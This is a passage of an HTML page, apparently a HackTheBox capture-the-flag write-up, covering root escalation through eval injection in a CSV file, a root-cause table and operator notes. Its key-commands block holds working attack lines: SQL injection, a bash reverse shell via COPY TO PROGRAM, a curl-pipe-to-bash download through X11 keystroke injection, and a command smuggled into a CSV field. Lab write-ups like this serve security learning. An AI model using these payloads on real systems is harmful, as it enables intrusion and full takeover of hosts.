+      <span class="dot dr"></span><span class="dot dy"></span><span class="dot dg"></span>
+      <span class="term-label">apply-duty-rates.sh (runs as root)</span>
+    </div>
+    <div class="term-body"><span class="pb">while</span><span class="po"> IFS=, read -r tax_class duty_pct vat_pct; </span><span class="pb">do</span><span class="po">
+  </span><span class="pb">if</span><span class="po"> ! [[ "$duty_pct" =~ ^[0-9]+$ &amp;&amp; "$vat_pct" =~ ^[0-9]+$ ]]; </span><span class="pb">then</span><span class="po"> exit 1; </span><span class="pb">fi</span><span class="po">
+  </span><span class="pr">eval "${tax_class}=${duty_pct}"</span><span class="po">          # tax_class is NOT validated
+</span><span class="pb">done</span><span class="po"> &lt; "$RATES"</span></div>
+  </div>
+
+  <p>Only <code>duty_pct</code>/<code>vat_pct</code> are checked numeric; <code>tax_class</code> is injected into <code>eval</code>. The script runs under <code>set -e</code>, so the payload must <em>start</em> with a command that succeeds — otherwise it aborts before your command runs. The trick is to end the injected field with a harmless assignment so <code>=${duty_pct}</code> has somewhere to land. Keep the file's required rows so the post-loop category check still passes:</p>
+
+  <div class="terminal">
+    <div class="term-bar">
+      <span class="dot dr"></span><span class="dot dy"></span><span class="dot dg"></span>
+      <span class="term-label">root via a CSV row</span>
+    </div>
+    <div class="term-body"><span class="pco"># append to the CSV; tax_class = "cat /root/root.txt > /tmp/rt …;b", duty=45, vat=20</span>
+<span class="pc">cat /root/root.txt &gt; /tmp/rt 2>&1;chmod 644 /tmp/rt;b,45,20</span>
+<span class="pco"># eval becomes:  cat … ;chmod … ;b=45   → command runs, then a valid assignment (no set -e abort)</span>
+<span class="pc">cp /tmp/poc.csv /opt/vrs/data/duty-rates.csv   # modifies the file → fires the .path unit</span>
+<span class="pd">$ </span><span class="pc">cat /tmp/rt</span>   <span class="pg">[redacted — root flag]</span></div>
+  </div>
+
+  <h2>Why it worked</h2>
+
+  <table class="st">
+    <tr><th>Stage</th><th>Root cause</th></tr>
+    <tr><td>→ injection point</td><td>A structured barcode field reaches a backend without the format parser treating its contents as data (CWE-20 — the pass is attacker-controlled input)</td></tr>
+    <tr><td>→ SQL injection</td><td>The airline-use string is interpolated into an <code>INSERT</code> with no parameterisation (CWE-89)</td></tr>
+    <tr><td>→ postgres shell</td><td>The web role holds <code>pg_execute_server_program</code>, so <code>COPY … TO PROGRAM</code> is OS command execution (CWE-250 — over-privileged DB role)</td></tr>
+    <tr><td>→ kiosk user</td><td>A world-writable X11 socket with no auth lets any local process synthesize input into the GUI session (CWE-732 / CWE-306)</td></tr>
+    <tr><td>→ root</td><td>A root-triggered script runs <code>eval</code> on an unvalidated field from a group-writable file (CWE-78 — command injection via <code>eval</code>)</td></tr>
+  </table>
+
+  <h2>Operator notes — from macOS</h2>
+
+  <ul>
+    <li><strong>Let the errors build the barcode.</strong> The <code>/verify</code> endpoint returns a precise error per failed check (<code>CART_EMPTY</code> → <code>ISSUER_NOT_INTERLINE</code> → <code>ITEM17_MISMATCH</code>). Treat each as the next instruction rather than guessing the whole BCBP at once.</li>
+    <li><strong>Prove the role, don't assume it.</strong> The divide-by-zero <code>pg_has_role</code> check turns a blind "maybe RCE" into a confirmed yes/no before you commit to a reverse shell.</li>
+    <li><strong>XTEST is a full input device.</strong> A world-writable <code>:0</code> plus <code>python3-xlib</code> replaces <code>xdotool</code> entirely — but you own the whole keyboard layer, so you need a correct keysym map (including Shift for <code>: | &gt; &amp;</code>) or characters vanish silently.</li>
+    <li><strong>Reverse shells into macOS.</strong> The host application firewall drops inbound to <code>nc</code>; catch under <code>python3</code> (already trusted for the HTTP delivery server). <code>COPY … TO PROGRAM</code> holding the HTTP request open is a feature, not a failure.</li>
+  </ul>
+
+  <h2>Key commands</h2>
+
+  <div class="terminal">
+    <div class="term-bar">
+      <span class="dot dr"></span><span class="dot dy"></span><span class="dot dg"></span>
+      <span class="term-label">quick reference</span>
+    </div>
+    <div class="term-body"><span class="pco"># 1. build a valid BCBP (session + issuer==carrier + legal item17), inject into airline_use</span>
+<span class="pc">python3 bcbp.py "');SELECT pg_sleep(5);--"           # stacked SQLi confirmed</span>
+
+<span class="pco"># 2. COPY TO PROGRAM → shell as postgres</span>
+<span class="pc">python3 bcbp.py "');COPY (SELECT '') TO PROGRAM 'bash -c \"bash -i >& /dev/tcp/&lt;VPN&gt;/4444 0>&1\"';--"</span>
+
+<span class="pco"># 3. X11/XTEST pivot → shell as dutyfree-kiosk → user.txt</span>
+<span class="pc">DISPLAY=:0 python3 xinject.py 'curl -s &lt;VPN&gt;:8000/k.sh|bash'   # Ctrl+Alt+T → xterm → type cmd</span>
+
+<span class="pco"># 4. CSV/eval privesc via the systemd .path unit → root</span>
+<span class="pc">printf '%s\n' 'cat /root/root.txt > /tmp/rt 2>&1;chmod 644 /tmp/rt;b,45,20' >> /tmp/poc.csv</span>
+<span class="pc">cp /tmp/poc.csv /opt/vrs/data/duty-rates.csv && sleep 2 && cat /tmp/rt</span></div>
+  </div>
+
+</div>
+<div class="htb-cta">
+  <a href="https://app.hackthebox.com/users/332355" target="_blank" rel="noopener">
+    <svg viewBox="0 0 24 24"><polygon points="12 2 22 8.5 22 15.5 12 22 2 15.5 2 8.5"/><line x1="12" y1="22" x2="12" y2="15.5"/><polyline points="22 8.5 12 15.5 2 8.5"/></svg>
+    <span><span class="l-t">HackTheBox</span><span class="l-s">My HTB profile &amp; more boxes</span></span>
+    <span class="l-x">↗</span>
+  </a>
+  <a href="https://github.com/s-markakis" target="_blank" rel="noopener">
+    <svg viewBox="0 0 24 24"><path d="M9 19c-5 1.5-5-2.5-7-3m14 6v-3.87a3.37 3.37 0 0 0-.94-2.61c3.14-.35 6.44-1.54 6.44-7A5.44 5.44 0 0 0 20 4.77 5.07 5.07 0 0 0 19.91 1S18.73.65 16 2.48a13.38 13.38 0 0 0-7 0C6.27.65 5.09 1 5.09 1A5.07 5.07 0 0 0 5 4.77a5.44 5.44 0 0 0-1.5 3.78c0 5.42 3.3 6.61 6.44 7A3.37 3.37 0 0 0 9 18.13V22"/></svg>
+    <span><span class="l-t">GitHub</span><span class="l-s">Open-source security &amp; automation tools</span></span>
+    <span class="l-x">↗</span>
+  </a>
+</div>
+<footer>
+  <span>© 2026 <a href="https://s-markakis.github.io/index.html">S. Markakis</a></span>
+  <span><a href="https://s-markakis.github.io/blog.html">← All posts</a></span>
+</footer>
+
+<script src="../js/i18n.js" defer></script>
+<script src="../js/nav.js" defer></script>
+<script src="../js/writeup-sidebar.js" defer></script>
+<script src="../js/writeup-enhance.js" defer></script>
+</body>
+</html>
